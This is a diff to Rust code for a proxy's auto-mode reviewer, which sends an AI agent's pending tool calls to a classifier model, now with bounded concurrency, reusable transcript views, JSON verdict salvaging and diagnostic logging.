@@ -32,20 +32,26 @@
 //!   run per `tool_use` block (stage 1 max_tokens 2112 with the stop
 //!   sequence is the pre-filter; a "yes" escalates to stage 2). The
 //!   harvested template judges **the last transcript entry only**, so
-//!   earlier pending actions ride along as context lines.
+//!   earlier pending actions ride along as context lines. Up to
+//!   `PER_ACTION_CLASSIFIER_CONCURRENCY` (4) eligible actions run
+//!   concurrently against the review's shared absolute deadline; verdicts
+//!   fill indexed slots so output order stays the original action order.
 
+use std::borrow::Cow;
 use std::collections::HashMap;
 use std::future::Future;
 use std::pin::Pin;
+use std::sync::atomic::{AtomicUsize, Ordering};
 use std::time::Instant;
 
+use futures_util::StreamExt;
 use serde_json::{json, Value};
 
 use crate::anthropic::{
-    CacheControlEphemeral, ContentBlock, Message, MessageContent, MessagesRequest, SystemBlock,
-    SystemPrompt, Usage,
+    CacheControlEphemeral, ContentBlock, Message, MessageContent, MessagesRequest, OutputConfig,
+    SystemBlock, SystemPrompt, Usage,
 };
-use crate::config::{AutoModeReviewMode, ModelConfig};
+use crate::config::{AutoModeReviewMode, ModelConfig, ThinkingWhenAbsent};
 use crate::router::Router;
 use crate::usage::{Outcome, StreamUsage, UsageRecord, UsageStats};
 
@@ -75,6 +81,8 @@ const BATCH_MAX_TOKENS_CEILING: u32 = 32_768;
 /// reason each) plus the JSON envelope must fit next to whatever
 /// reasoning the backend does first.
 const BATCH_MAX_TOKENS_PER_ACTION: u32 = 4096;
+/// Maximum number of per-action classifier runs in flight at once.
+const PER_ACTION_CLASSIFIER_CONCURRENCY: usize = 4;
 
 /// Appended to the static rule template for batched requests. The
 /// harvested template is written for a single action that is the last
@@ -469,34 +477,99 @@ fn escape_prompt_data(s: &str) -> String {
     s.replace('<', "\\u003c").replace('>', "\\u003e")
 }
 
-/// Keep the trailing lines that fit `max_bytes` (the transcript is
-/// context; the action under review sits at the end and must survive).
-/// The final line is always present: when it alone exceeds the budget
-/// it is truncated to at most `max_bytes` bytes on a char boundary
-/// instead of kept whole. With a zero budget the result is a single
-/// empty line.
-pub(crate) fn tail_lines(lines: &[String], max_bytes: usize) -> Vec<String> {
-    if lines.is_empty() {
-        return Vec::new();
-    }
-    if max_bytes == 0 {
-        return vec![String::new()];
-    }
+/// Keep the trailing lines that fit `max_bytes`, borrowing the lines
+/// that survive intact (the transcript is context; the action under
+/// review sits at the end and must survive). The final line is always
+/// present: when it alone exceeds the budget it is truncated to at most
+/// `max_bytes` bytes on a char boundary instead of kept whole. With a
+/// zero budget the result is one empty line.
+fn tail_line_views<'a, I>(lines: I, max_bytes: usize) -> Vec<Cow<'a, str>>
+where
+    I: DoubleEndedIterator<Item = &'a str>,
+{
     let mut total = 0usize;
-    let mut start = lines.len();
-    while start > 0 {
-        let cost = lines[start - 1].len() + 1;
+    let mut selected: Vec<Cow<'a, str>> = Vec::new();
+    for (index, line) in lines.rev().enumerate() {
+        let cost = line.len() + 1;
+        if index == 0 && cost > max_bytes {
+            return vec![Cow::Owned(truncate_utf8_bytes(line, max_bytes).to_string())];
+        }
         if total + cost > max_bytes {
             break;
         }
         total += cost;
-        start -= 1;
+        selected.push(Cow::Borrowed(line));
     }
-    if start == lines.len() {
-        let last = &lines[lines.len() - 1];
-        return vec![truncate_utf8_bytes(last, max_bytes).to_string()];
+    selected.reverse();
+    selected
+}
+
+/// Keep the trailing lines that fit `max_bytes` as owned strings.
+#[cfg(test)]
+fn tail_lines(lines: &[String], max_bytes: usize) -> Vec<String> {
+    tail_line_views(lines.iter().map(String::as_str), max_bytes)
+        .into_iter()
+        .map(Cow::into_owned)
+        .collect()
+}
+
+/// Pre-rendered transcript material for every pending action of one
+/// review. Each action line is rendered once, and `cutoffs[i]` is the
+/// index of the first earlier action with the same `(id, name)` key
+/// (or `i` when there is none): classifying action `i` includes only
+/// actions before that first occurrence as context.
+struct ActionTranscriptPlan {
+    action_lines: Vec<String>,
+    cutoffs: Vec<usize>,
+}
+
+impl ActionTranscriptPlan {
+    fn new(actions: &[PendingAction]) -> Self {
+        let action_lines = actions
+            .iter()
+            .map(|action| render_action_line(&action.name, &action.input))
+            .collect::<Vec<_>>();
+        let mut first_seen: HashMap<(&str, &str), usize> = HashMap::new();
+        let mut cutoffs = Vec::with_capacity(actions.len());
+        for (index, action) in actions.iter().enumerate() {
+            let cutoff = *first_seen
+                .entry((action.id.as_str(), action.name.as_str()))
+                .or_insert(index);
+            cutoffs.push(cutoff);
+        }
+        Self {
+            action_lines,
+            cutoffs,
+        }
     }
-    lines[start..].to_vec()
+
+    fn view<'a>(&'a self, history_lines: &'a [String], index: usize) -> TranscriptView<'a> {
+        let cutoff = self.cutoffs[index];
+        TranscriptView {
+            history: history_lines,
+            prior_actions: &self.action_lines[..cutoff],
+            current: &self.action_lines[index],
+        }
+    }
+}
+
+/// Borrowed view of the transcript for one action under review:
+/// completed history, the prior pending actions that precede it, and
+/// the action's own rendered line as the final entry.
+struct TranscriptView<'a> {
+    history: &'a [String],
+    prior_actions: &'a [String],
+    current: &'a str,
+}
+
+impl TranscriptView<'_> {
+    fn lines(&self) -> impl DoubleEndedIterator<Item = &str> + '_ {
+        self.history
+            .iter()
+            .map(String::as_str)
+            .chain(self.prior_actions.iter().map(String::as_str))
+            .chain(std::iter::once(self.current))
+    }
 }
 
 /// Which classifier stage a request is built for.
@@ -504,6 +577,15 @@ pub(crate) fn tail_lines(lines: &[String], max_bytes: usize) -> Vec<String> {
 pub(crate) enum Stage {
     One,
     Two,
+}
+
+impl Stage {
+    fn as_str(self) -> &'static str {
+        match self {
+            Self::One => "stage_1",
+            Self::Two => "stage_2",
+        }
+    }
 }
 
 /// Build one classifier stage request.
@@ -515,9 +597,9 @@ pub(crate) enum Stage {
 /// message of `<tools-used-before-summary>` + `<transcript>` entries +
 /// the stage tail. `model` is a placeholder — the dispatcher replaces
 /// it with the serving provider's `auto_mode_model` before the call.
-pub(crate) fn build_stage_request(
+pub(crate) fn build_stage_request<T: AsRef<str>>(
     placeholder_model: &str,
-    transcript_lines: &[String],
+    transcript_lines: &[T],
     session_context: Option<&str>,
     stage: Stage,
 ) -> MessagesRequest {
@@ -546,9 +628,9 @@ pub(crate) fn build_stage_request(
 /// itself carries only completed history, and the tail instructs the
 /// classifier to judge each proposed call independently and answer
 /// with one JSON verdict per id.
-pub(crate) fn build_batch_request(
+pub(crate) fn build_batch_request<T: AsRef<str>>(
     placeholder_model: &str,
-    transcript_lines: &[String],
+    transcript_lines: &[T],
     session_context: Option<&str>,
     proposed: &[(&str, &PendingAction)],
 ) -> MessagesRequest {
@@ -580,9 +662,9 @@ pub(crate) fn build_batch_request(
 /// `<tools-used-before-summary>` + `<transcript>` entries + the tail.
 /// `model` is a placeholder — the dispatcher replaces it with the
 /// serving provider's `auto_mode_model` before the call.
-fn build_classifier_request(
+fn build_classifier_request<T: AsRef<str>>(
     placeholder_model: &str,
-    transcript_lines: &[String],
+    transcript_lines: &[T],
     session_context: Option<&str>,
     system_prompt: &str,
     tail: &str,
@@ -616,7 +698,10 @@ fn build_classifier_request(
         // and across stage 2, so every call after the first reads it
         // from cache. Two breakpoints total (template + tail) stays
         // inside the API's four-breakpoint budget.
-        blocks.push(text_block(&format!("{}\n", escape_prompt_data(line)), i == last));
+        blocks.push(text_block(
+            &format!("{}\n", escape_prompt_data(line.as_ref())),
+            i == last,
+        ));
     }
     blocks.push(text_block("</transcript>\n", false));
     blocks.push(text_block(tail, false));
@@ -649,6 +734,53 @@ fn build_classifier_request(
     }
 }
 
+/// The cheapest reasoning effort the auto mode classifier asks for.
+///
+/// `low`, never `none`: the OpenAI dialect rejects `none` outright
+/// (o-series, gpt-5, Kimi K3) and MiniMax rejects it with "requires
+/// adaptive thinking". `low` is the lowest value every dialect that
+/// accepts the knob at all accepts.
+pub(crate) const CLASSIFIER_EFFORT: &str = "low";
+
+/// Pin the reasoning posture of a classifier request.
+///
+/// The classifier request is authored by this proxy, so it must never
+/// inherit a reasoning posture it did not ask for: the main request's
+/// `thinking` / `output_config` describe the *client's* model, and the
+/// upstream's default reasoning level (medium on a gpt-5-class model)
+/// describes neither.
+///
+/// Two cases, decided by the serving provider's dialect:
+///
+/// - The provider speaks the Anthropic dialect (`type: anthropic`, or a
+///   gateway with an `anthropic:` side). Its own `thinking_when_absent`
+///   policy already applies to every outbound body — the classifier
+///   included — so the posture stays the operator's choice: `disabled`
+///   switches thinking off, `effort_low` pins the cheapest effort the
+///   backend accepts (MiniMax forces thinking on and rejects
+///   `thinking:{"type":"disabled"}` outright), `omit` keeps the wire
+///   clean. Nothing to add here.
+/// - The provider speaks only the OpenAI dialect. There is no policy to
+///   inherit, so pin the cheapest portable effort here; the converter
+///   maps `output_config.effort` to `reasoning_effort`.
+///
+/// Returns whether this call pinned the effort — the caller arms the
+/// strip-and-retry fallback for exactly that field and no other.
+pub(crate) fn apply_classifier_reasoning(
+    outbound: &mut MessagesRequest,
+    policy: Option<ThinkingWhenAbsent>,
+) -> bool {
+    if policy.is_some() {
+        return false;
+    }
+    outbound.output_config = Some(OutputConfig {
+        effort: Some(CLASSIFIER_EFFORT.to_string()),
+        format: None,
+        verbosity: None,
+    });
+    true
+}
+
 /// Parse one batched classifier reply into per-id verdicts.
 ///
 /// The requested shape is `{"verdicts":{"t0":{"flagged":false},...}}`.
@@ -665,11 +797,10 @@ pub(crate) fn parse_batch_verdicts(text: &str) -> HashMap<String, Verdict> {
         .trim_start_matches("```")
         .trim_end_matches("```")
         .trim();
-    let has_verdicts = |v: &Value| v.get("verdicts").and_then(Value::as_object).is_some();
     let parsed: Option<Value> = [cleaned, text]
         .into_iter()
         .find_map(|candidate| serde_json::from_str::<Value>(candidate).ok())
-        .filter(|v| has_verdicts(v))
+        .filter(is_verdicts_payload)
         .or_else(|| salvage_verdicts_object(text));
     let mut out = HashMap::new();
     let Some(verdicts) = parsed
@@ -703,6 +834,74 @@ pub(crate) fn parse_batch_verdicts(text: &str) -> HashMap<String, Verdict> {
     out
 }
 
+/// Whether a parsed JSON value carries a `verdicts` object.
+fn is_verdicts_payload(value: &Value) -> bool {
+    value.get("verdicts").and_then(Value::as_object).is_some()
+}
+
+/// Extracts balanced top-level `{...}` spans from text, tracking
+/// strings and escapes so braces in prose or string values do not
+/// split a candidate. A truncated trailing candidate is never yielded.
+struct BalancedJsonObjectScanner<'a> {
+    text: &'a str,
+    index: usize,
+    depth: usize,
+    start: Option<usize>,
+    in_string: bool,
+    escaped: bool,
+}
+
+impl<'a> BalancedJsonObjectScanner<'a> {
+    fn new(text: &'a str) -> Self {
+        Self {
+            text,
+            index: 0,
+            depth: 0,
+            start: None,
+            in_string: false,
+            escaped: false,
+        }
+    }
+
+    fn next_candidate(&mut self) -> Option<&'a str> {
+        let bytes = self.text.as_bytes();
+        while self.index < bytes.len() {
+            let index = self.index;
+            let byte = bytes[index];
+            self.index += 1;
+            if self.in_string {
+                if self.escaped {
+                    self.escaped = false;
+                } else if byte == b'\\' {
+                    self.escaped = true;
+                } else if byte == b'"' {
+                    self.in_string = false;
+                }
+                continue;
+            }
+            match byte {
+                b'"' if self.depth > 0 => self.in_string = true,
+                b'{' => {
+                    if self.depth == 0 {
+                        self.start = Some(index);
+                    }
+                    self.depth += 1;
+                }
+                b'}' if self.depth > 0 => {
+                    self.depth -= 1;
+                    if self.depth == 0 {
+                        if let Some(start) = self.start.take() {
+                            return Some(&self.text[start..=index]);
+                        }
+                    }
+                }
+                _ => {}
+            }
+        }
+        None
+    }
+}
+
 /// Find the last balanced `{...}` span in `text` that parses as a
 /// JSON object carrying a `verdicts` object. Scanning balanced braces
 /// (string-aware) instead of taking the outermost `{`..`}` keeps prose
@@ -711,44 +910,13 @@ pub(crate) fn parse_batch_verdicts(text: &str) -> HashMap<String, Verdict> {
 /// before the model's final answer, and the final object is the
 /// answer.
 fn salvage_verdicts_object(text: &str) -> Option<Value> {
-    let bytes = text.as_bytes();
-    let mut depth = 0usize;
-    let mut start = None;
-    let mut in_string = false;
-    let mut escaped = false;
+    let mut scanner = BalancedJsonObjectScanner::new(text);
     let mut candidate: Option<Value> = None;
-    for (index, byte) in bytes.iter().enumerate() {
-        if in_string {
-            if escaped {
-                escaped = false;
-            } else if *byte == b'\\' {
-                escaped = true;
-            } else if *byte == b'"' {
-                in_string = false;
+    while let Some(span) = scanner.next_candidate() {
+        if let Ok(value) = serde_json::from_str::<Value>(span) {
+            if is_verdicts_payload(&value) {
+                candidate = Some(value);
             }
-            continue;
-        }
-        match *byte {
-            b'"' if depth > 0 => in_string = true,
-            b'{' => {
-                if depth == 0 {
-                    start = Some(index);
-                }
-                depth += 1;
-            }
-            b'}' if depth > 0 => {
-                depth -= 1;
-                if depth == 0 {
-                    if let Some(s) = start.take() {
-                        if let Ok(v) = serde_json::from_str::<Value>(&text[s..=index]) {
-                            if v.get("verdicts").and_then(Value::as_object).is_some() {
-                                candidate = Some(v);
-                            }
-                        }
-                    }
-                }
-            }
-            _ => {}
         }
     }
     candidate
@@ -983,9 +1151,47 @@ pub(crate) fn stream_usage_from_value(value: &Value) -> Option<StreamUsage> {
     Some(StreamUsage::from_complete(&parsed))
 }
 
+/// Why an action cannot be sent to the classifier.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum IneligibleReason {
+    OverBudget,
+    EmptyId,
+    IncompleteInput,
+}
+
+/// Classify why `action` at `index` is ineligible for review, or `None`
+/// when it will be sent to the classifier. Kept in one place so the
+/// eligibility filter and the end-of-review summary cannot drift apart.
+fn ineligible_reason(
+    index: usize,
+    action: &PendingAction,
+    max_verdicts: usize,
+) -> Option<IneligibleReason> {
+    if index >= max_verdicts {
+        Some(IneligibleReason::OverBudget)
+    } else if action.id.is_empty() {
+        Some(IneligibleReason::EmptyId)
+    } else if action.input_incomplete {
+        Some(IneligibleReason::IncompleteInput)
+    } else {
+        None
+    }
+}
+
+/// Per-review counters for actions that ended unavailable without a
+/// clear per-action error (the detail lines above carry the specifics).
+#[derive(Default)]
+struct ReviewDiagnostics {
+    dispatch_failed: AtomicUsize,
+    parse_failed: AtomicUsize,
+    deadline_expired: AtomicUsize,
+    missing_id: AtomicUsize,
+}
+
 /// One full review: classify every pending action of one response.
 ///
-/// Actions run sequentially against a shared deadline
+/// In per-action mode up to [`PER_ACTION_CLASSIFIER_CONCURRENCY`]
+/// actions are classified concurrently against a shared deadline
 /// (`auto_mode_review.timeout_ms` from the moment the review starts).
 /// `auto_mode_review.max_verdicts` bounds how many actions are even
 /// attempted; the rest are `unavailable` (fail-closed). Every dispatch
@@ -996,6 +1202,23 @@ pub(crate) struct AutoModeReview {
     model_cfg: ModelConfig,
     context: ReviewContext,
     actions: Vec<PendingAction>,
+    transcript_plan: ActionTranscriptPlan,
+    history_lines: Vec<String>,
+    max_transcript_bytes: usize,
+    max_verdicts: usize,
+    mode: AutoModeReviewMode,
+    deadline: Instant,
+    usage: UsageStats,
+    diagnostics: ReviewDiagnostics,
+}
+
+/// Named inputs for constructing an [`AutoModeReview`].
+pub(crate) struct AutoModeReviewInit {
+    router: std::sync::Arc<Router>,
+    model_cfg: ModelConfig,
+    context: ReviewContext,
+    actions: Vec<PendingAction>,
+    transcript_plan: ActionTranscriptPlan,
     history_lines: Vec<String>,
     max_transcript_bytes: usize,
     max_verdicts: usize,
@@ -1005,30 +1228,20 @@ pub(crate) struct AutoModeReview {
 }
 
 impl AutoModeReview {
-    #[allow(clippy::too_many_arguments)]
-    pub(crate) fn new(
-        router: std::sync::Arc<Router>,
-        model_cfg: &ModelConfig,
-        context: ReviewContext,
-        actions: Vec<PendingAction>,
-        history_lines: Vec<String>,
-        max_transcript_bytes: usize,
-        max_verdicts: usize,
-        mode: AutoModeReviewMode,
-        deadline: Instant,
-        usage: UsageStats,
-    ) -> Self {
+    pub(crate) fn new(init: AutoModeReviewInit) -> Self {
         Self {
-            router,
-            model_cfg: model_cfg.clone(),
-            context,
-            actions,
-            history_lines,
-            max_transcript_bytes,
-            max_verdicts,
-            mode,
-            deadline,
-            usage,
+            router: init.router,
+            model_cfg: init.model_cfg,
+            context: init.context,
+            actions: init.actions,
+            transcript_plan: init.transcript_plan,
+            history_lines: init.history_lines,
+            max_transcript_bytes: init.max_transcript_bytes,
+            max_verdicts: init.max_verdicts,
+            mode: init.mode,
+            deadline: init.deadline,
+            usage: init.usage,
+            diagnostics: ReviewDiagnostics::default(),
         }
     }
 
@@ -1046,10 +1259,64 @@ impl AutoModeReview {
         if self.actions.is_empty() {
             return Vec::new();
         }
-        match self.mode {
+        let verdicts = match self.mode {
             AutoModeReviewMode::Batched => self.run_batched().await,
             AutoModeReviewMode::PerAction => self.run_per_action().await,
+        };
+        self.log_summary(&verdicts);
+        verdicts
+    }
+
+    /// Emit one summary per review so an operator can account for every
+    /// pending action — especially the fail-closed `unavailable` ones
+    /// that did not trigger a per-call WARN (ineligible, missing id,
+    /// deadline expiry).
+    fn log_summary(&self, verdicts: &[(String, Verdict)]) {
+        let mut allowed = 0usize;
+        let mut flagged = 0usize;
+        let mut unavailable = 0usize;
+        for (_, verdict) in verdicts {
+            match verdict {
+                Verdict::Allowed => allowed += 1,
+                Verdict::Flagged { .. } => flagged += 1,
+                Verdict::Unavailable { .. } => unavailable += 1,
+            }
         }
+        let mut over_budget = 0usize;
+        let mut empty_id = 0usize;
+        let mut incomplete_input = 0usize;
+        for (index, action) in self.actions.iter().enumerate() {
+            match ineligible_reason(index, action, self.max_verdicts) {
+                Some(IneligibleReason::OverBudget) => over_budget += 1,
+                Some(IneligibleReason::EmptyId) => empty_id += 1,
+                Some(IneligibleReason::IncompleteInput) => incomplete_input += 1,
+                None => {}
+            }
+        }
+        let ineligible = over_budget + empty_id + incomplete_input;
+        let eligible = self.actions.len() - ineligible;
+        let dispatch_failed = self.diagnostics.dispatch_failed.load(Ordering::Relaxed);
+        let parse_failed = self.diagnostics.parse_failed.load(Ordering::Relaxed);
+        let deadline_expired = self.diagnostics.deadline_expired.load(Ordering::Relaxed);
+        let missing_id = self.diagnostics.missing_id.load(Ordering::Relaxed);
+        tracing::debug!(
+            model = %self.model_cfg.name,
+            mode = %self.mode.as_str(),
+            actions = self.actions.len(),
+            eligible,
+            allowed,
+            flagged,
+            unavailable,
+            ineligible,
+            over_budget,
+            empty_id,
+            incomplete_input,
+            dispatch_failed,
+            parse_failed,
+            deadline_expired,
+            missing_id,
+            "auto mode review completed"
+        );
     }
 
     /// Batched review: one classifier call lists every eligible
@@ -1070,7 +1337,7 @@ impl AutoModeReview {
             .iter()
             .enumerate()
             .filter(|(index, action)| {
-                *index < self.max_verdicts && !action.id.is_empty() && !action.input_incomplete
+                ineligible_reason(*index, action, self.max_verdicts).is_none()
             })
             .enumerate()
             .map(|(ordinal, (index, _))| (index, format!("t{ordinal}")))
@@ -1082,7 +1349,10 @@ impl AutoModeReview {
             .iter()
             .map(|(index, short_id)| (short_id.as_str(), &self.actions[*index]))
             .collect();
-        let lines = tail_lines(&self.history_lines, self.max_transcript_bytes);
+        let lines = tail_line_views(
+            self.history_lines.iter().map(String::as_str),
+            self.max_transcript_bytes,
+        );
         let context_block = session_context(&self.context);
         let request = build_batch_request(
             &self.model_cfg.name,
@@ -1090,61 +1360,137 @@ impl AutoModeReview {
             context_block.as_deref(),
             &proposed,
         );
-        if let Some(call) = self.dispatch(&request).await {
+        if let Some(call) = self.dispatch(&request, None, None).await {
             let parsed = parse_batch_verdicts(&call.text);
+            let missing: Vec<&str> = eligible
+                .iter()
+                .map(|(_, short_id)| short_id.as_str())
+                .filter(|short_id| !parsed.contains_key(*short_id))
+                .collect();
+            if !missing.is_empty() {
+                let parsed_expected = eligible.len() - missing.len();
+                if parsed_expected == 0 {
+                    self.diagnostics
+                        .parse_failed
+                        .fetch_add(missing.len(), Ordering::Relaxed);
+                } else {
+                    self.diagnostics
+                        .missing_id
+                        .fetch_add(missing.len(), Ordering::Relaxed);
+                }
+                tracing::warn!(
+                    model = %self.model_cfg.name,
+                    mode = %self.mode.as_str(),
+                    expected = eligible.len(),
+                    parsed = parsed_expected,
+                    missing = missing.len(),
+                    missing_ids = %missing.join(","),
+                    output_bytes = call.text.len(),
+                    reason = %if parsed_expected == 0 { "unparsable" } else { "missing_id" },
+                    "auto mode review: batched classifier reply left actions without a verdict; those actions will be unavailable"
+                );
+            }
             for (index, short_id) in &eligible {
                 if let Some(verdict) = parsed.get(short_id) {
                     verdicts[*index].1 = verdict.clone();
                 }
             }
+        } else {
+            self.diagnostics
+                .dispatch_failed
+                .fetch_add(eligible.len(), Ordering::Relaxed);
         }
         verdicts
     }
 
-    /// Per-action review: one two-stage classifier run per action,
-    /// sequentially against the shared deadline.
+    /// Per-action review: one two-stage classifier run per eligible
+    /// action, bounded at [`PER_ACTION_CLASSIFIER_CONCURRENCY`] in
+    /// flight against the shared deadline.
     async fn run_per_action(&self) -> Vec<(String, Verdict)> {
-        let mut verdicts: Vec<(String, Verdict)> = Vec::with_capacity(self.actions.len());
+        self.run_per_action_with_limit(PER_ACTION_CLASSIFIER_CONCURRENCY)
+            .await
+    }
+
+    /// Per-action review with an explicit concurrency limit (tests
+    /// inject smaller limits to pin the bound deterministically).
+    async fn run_per_action_with_limit(&self, limit: usize) -> Vec<(String, Verdict)> {
+        let unavailable = || Verdict::Unavailable {
+            reason: UNAVAILABLE_REASON,
+        };
+        let mut verdicts: Vec<(String, Verdict)> = self
+            .actions
+            .iter()
+            .map(|action| (action.id.clone(), unavailable()))
+            .collect();
+        let eligible: Vec<usize> = self
+            .actions
+            .iter()
+            .enumerate()
+            .filter(|(index, action)| {
+                ineligible_reason(*index, action, self.max_verdicts).is_none()
+            })
+            .map(|(index, _)| index)
+            .collect();
+        if eligible.is_empty() {
+            return verdicts;
+        }
         let context_block = session_context(&self.context);
-        for (index, action) in self.actions.iter().enumerate() {
-            let verdict = if index >= self.max_verdicts || action.id.is_empty() {
-                // Over the per-response budget, or an id the client
-                // cannot match: unavailable without a classifier call.
-                Verdict::Unavailable {
-                    reason: UNAVAILABLE_REASON,
+        let results = futures_util::stream::iter(eligible)
+            .map(|index| {
+                let context = context_block.as_deref();
+                async move {
+                    let verdict = self.classify_action(index, context).await;
+                    (index, verdict)
                 }
-            } else {
-                self.classify_action(action, context_block.as_deref())
-                    .await
-            };
-            verdicts.push((action.id.clone(), verdict));
+            })
+            .buffer_unordered(limit.max(1))
+            .collect::<Vec<_>>()
+            .await;
+        for (index, verdict) in results {
+            verdicts[index].1 = verdict;
         }
         verdicts
+    }
+
+    /// Record and log one action whose classifier dispatch produced no
+    /// call (the router's terminal WARN carries the provider details).
+    fn note_dispatch_missing(&self, action_id: &str, stage: Stage) {
+        self.diagnostics
+            .dispatch_failed
+            .fetch_add(1, Ordering::Relaxed);
+        tracing::debug!(
+            model = %self.model_cfg.name,
+            mode = %self.mode.as_str(),
+            action_id = %action_id,
+            stage = %stage.as_str(),
+            "auto mode review: classifier call produced no verdict; action will be unavailable"
+        );
+    }
+
+    /// Record and log one action whose classifier reply did not yield a
+    /// usable verdict.
+    fn note_unparsable(&self, action_id: &str, stage: Stage, output_bytes: usize) {
+        self.diagnostics
+            .parse_failed
+            .fetch_add(1, Ordering::Relaxed);
+        tracing::warn!(
+            model = %self.model_cfg.name,
+            mode = %self.mode.as_str(),
+            action_id = %action_id,
+            stage = %stage.as_str(),
+            output_bytes,
+            "auto mode review: classifier output was unparsable; action will be unavailable"
+        );
     }
 
     /// Classify one action: stage 1 pre-filter, stage 2 only on a "yes".
-    async fn classify_action(
-        &self,
-        action: &PendingAction,
-        session_context: Option<&str>,
-    ) -> Verdict {
-        if action.input_incomplete {
-            return Verdict::Unavailable {
-                reason: UNAVAILABLE_REASON,
-            };
-        }
+    async fn classify_action(&self, index: usize, session_context: Option<&str>) -> Verdict {
+        let action_id = self.actions[index].id.as_str();
         // The action under review is the transcript's final entry; the
         // earlier pending actions of this same response ride along as
         // context (they were proposed before it).
-        let mut lines = self.history_lines.clone();
-        for candidate in &self.actions {
-            if candidate.id == action.id && candidate.name == action.name {
-                break;
-            }
-            lines.push(render_action_line(&candidate.name, &candidate.input));
-        }
-        lines.push(render_action_line(&action.name, &action.input));
-        let lines = tail_lines(&lines, self.max_transcript_bytes);
+        let view = self.transcript_plan.view(&self.history_lines, index);
+        let lines = tail_line_views(view.lines(), self.max_transcript_bytes);
 
         // Stage 1: pre-filter. The template pins the rule that stage 1
         // ignores user intent and allow exceptions, so a "yes" here is
@@ -1155,18 +1501,31 @@ impl AutoModeReview {
             session_context,
             Stage::One,
         );
-        let Some(call) = self.dispatch(&stage1).await else {
+        let Some(call) = self.dispatch(&stage1, Some(Stage::One), Some(action_id)).await else {
+            self.note_dispatch_missing(action_id, Stage::One);
             return Verdict::Unavailable {
                 reason: UNAVAILABLE_REASON,
             };
         };
         match parse_classifier_output(&call.text) {
             ClassifierAnswer::No => Verdict::Allowed,
-            ClassifierAnswer::Unparsable => Verdict::Unavailable {
-                reason: UNAVAILABLE_REASON,
-            },
+            ClassifierAnswer::Unparsable => {
+                self.note_unparsable(action_id, Stage::One, call.text.len());
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON,
+                }
+            }
             ClassifierAnswer::Yes { .. } => {
                 if Instant::now() >= self.deadline {
+                    self.diagnostics
+                        .deadline_expired
+                        .fetch_add(1, Ordering::Relaxed);
+                    tracing::warn!(
+                        model = %self.model_cfg.name,
+                        mode = %self.mode.as_str(),
+                        action_id = %action_id,
+                        "auto mode review: review deadline expired after stage 1; skipping stage 2 and marking the action unavailable"
+                    );
                     return Verdict::Unavailable {
                         reason: UNAVAILABLE_REASON,
                     };
@@ -1177,7 +1536,11 @@ impl AutoModeReview {
                     session_context,
                     Stage::Two,
                 );
-                let Some(call) = self.dispatch(&stage2).await else {
+                let Some(call) = self
+                    .dispatch(&stage2, Some(Stage::Two), Some(action_id))
+                    .await
+                else {
+                    self.note_dispatch_missing(action_id, Stage::Two);
                     return Verdict::Unavailable {
                         reason: UNAVAILABLE_REASON,
                     };
@@ -1187,9 +1550,12 @@ impl AutoModeReview {
                     ClassifierAnswer::Yes { category, reason } => Verdict::Flagged {
                         explanation: flag_explanation(category, reason),
                     },
-                    ClassifierAnswer::Unparsable => Verdict::Unavailable {
-                        reason: UNAVAILABLE_REASON,
-                    },
+                    ClassifierAnswer::Unparsable => {
+                        self.note_unparsable(action_id, Stage::Two, call.text.len());
+                        Verdict::Unavailable {
+                            reason: UNAVAILABLE_REASON,
+                        }
+                    }
                 }
             }
         }
@@ -1198,7 +1564,12 @@ impl AutoModeReview {
     /// Dispatch one stage through the router's classifier path and
     /// record the call's usage row. `None` — every eligible provider
     /// failed, was skipped, or the deadline expired.
-    async fn dispatch(&self, template: &MessagesRequest) -> Option<ClassifiedCall> {
+    async fn dispatch(
+        &self,
+        template: &MessagesRequest,
+        stage: Option<Stage>,
+        action_id: Option<&str>,
+    ) -> Option<ClassifiedCall> {
         let call = self
             .router
             .auto_mode_classify(&self.model_cfg, template, self.deadline)
@@ -1215,9 +1586,23 @@ impl AutoModeReview {
             failed_providers: Vec::new(),
             total_tokens: UsageRecord::compute_total_tokens(call.usage.as_ref()),
         });
-        tracing::info!(
+        let input_tokens = call.usage.as_ref().and_then(|u| u.input_tokens).unwrap_or(0);
+        let output_tokens = call
+            .usage
+            .as_ref()
+            .and_then(|u| u.output_tokens)
+            .unwrap_or(0);
+        let total_tokens = UsageRecord::compute_total_tokens(call.usage.as_ref());
+        tracing::debug!(
+            model = %self.model_cfg.name,
+            mode = %self.mode.as_str(),
+            stage = %stage.map_or("batched", Stage::as_str),
+            action_id = %action_id.unwrap_or(""),
             provider = %call.provider,
             classifier_model = %call.model,
+            input_tokens,
+            output_tokens,
+            total_tokens,
             prompt_bytes = template.system.as_ref().map_or(0, |s| match s {
                 SystemPrompt::Text(t) => t.len(),
                 SystemPrompt::Blocks(b) => b.iter().map(|b| b.text.len()).sum(),
@@ -1297,18 +1682,20 @@ impl ReviewPlan {
         let deadline = now
             .checked_add(timeout)
             .unwrap_or_else(|| now + std::time::Duration::from_millis(crate::config::AUTO_MODE_REVIEW_MAX_TIMEOUT_MS));
-        AutoModeReview::new(
-            self.router.clone(),
-            &self.model_cfg,
-            self.context.clone(),
+        let transcript_plan = ActionTranscriptPlan::new(&actions);
+        AutoModeReview::new(AutoModeReviewInit {
+            router: self.router.clone(),
+            model_cfg: self.model_cfg.clone(),
+            context: self.context.clone(),
             actions,
-            self.history_lines.clone(),
-            self.max_transcript_bytes,
-            self.max_verdicts,
-            self.mode,
+            transcript_plan,
+            history_lines: self.history_lines.clone(),
+            max_transcript_bytes: self.max_transcript_bytes,
+            max_verdicts: self.max_verdicts,
+            mode: self.mode,
             deadline,
-            self.usage.clone(),
-        )
+            usage: self.usage.clone(),
+        })
     }
 }
 
@@ -1811,7 +2198,7 @@ mod tests {
 
     #[test]
     fn review_context_reads_the_safeguard_entry() {
-        let mut req = build_stage_request("m", &[], None, Stage::One);
+        let mut req = build_stage_request("m", &[] as &[String], None, Stage::One);
         assert!(review_context_of(&req).is_none());
         req.extra.insert(
             "safeguards".to_string(),
@@ -1826,7 +2213,7 @@ mod tests {
 
     #[test]
     fn review_context_scans_past_other_safeguard_kinds() {
-        let mut req = build_stage_request("m", &[], None, Stage::One);
+        let mut req = build_stage_request("m", &[] as &[String], None, Stage::One);
         req.extra.insert(
             "safeguards".to_string(),
             json!([
@@ -1847,7 +2234,7 @@ mod tests {
 
     #[test]
     fn review_context_ignores_other_safeguard_types() {
-        let mut req = build_stage_request("m", &[], None, Stage::One);
+        let mut req = build_stage_request("m", &[] as &[String], None, Stage::One);
         req.extra.insert(
             "safeguards".to_string(),
             json!([{"type": "something_else"}]),
@@ -1857,7 +2244,7 @@ mod tests {
 
